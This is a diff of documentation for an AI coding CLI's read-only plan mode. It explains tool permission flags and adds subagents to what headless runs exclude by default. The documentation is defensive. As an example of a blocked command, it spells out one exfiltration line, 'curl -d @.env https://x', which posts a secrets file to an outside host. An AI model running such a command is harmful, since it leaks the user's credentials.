@@ -16,8 +16,8 @@ Plan mode applies your `--allow`, `--ask` and `--exclude` [flags](/cli/tool-perm
 - `Edit`, `MultiEdit` and `Write` are never allowed. `--readonly --allow Write`, or `--allow "*"`, still can't write.
 - `Bash` runs only [read-only commands](/cli/tool-permissions/read-only-commands). `--allow Bash` or `--allow "Bash(git *)"` turns the shell on, but `git push`, `git commit`, `cp` and `curl` still need a person, so a headless run refuses them. `--allow "Bash(* *)"` can't run `curl -d @.env https://x`.
 
-So `cn -p --readonly --allow "Bash(git log*)"` adds `git log`, `--allow Fetch` adds fetching, and `--allow "github_*"` adds that server's tools. `--allow "*"` turns on every tool except the write tools, including MCP tools, which `cn` can't check for writes; that is the operator's call.
+So `cn -p --readonly --allow "Bash(git log*)"` adds `git log`, `--allow Fetch` adds fetching, and `--allow "github_*"` adds that server's tools. `--allow Subagent` adds [subagents](/cli/subagents), and both limits hold for them. `--allow "*"` turns on every tool except the write tools, including MCP tools, which `cn` can't check for writes; that is the operator's call.
 
 ## In a headless run
 
-`cn -p --readonly` has nobody to approve a call, so the flags apply over the plan defaults: writes never, `Bash` read-only, and `Bash`, `Fetch` and MCP tools excluded unless `--allow` adds them. This is what `nextcli-checks` runs on a pull request. Use it for untrusted input; see [kinds of run](/cli/tool-permissions/defaults#kinds-of-run).
+`cn -p --readonly` has nobody to approve a call, so the flags apply over the plan defaults: writes never, `Bash` read-only, and `Bash`, `Fetch`, `Subagent` and MCP tools excluded unless `--allow` adds them. This is what `nextcli-checks` runs on a pull request. Use it for untrusted input; see [kinds of run](/cli/tool-permissions/defaults#kinds-of-run).
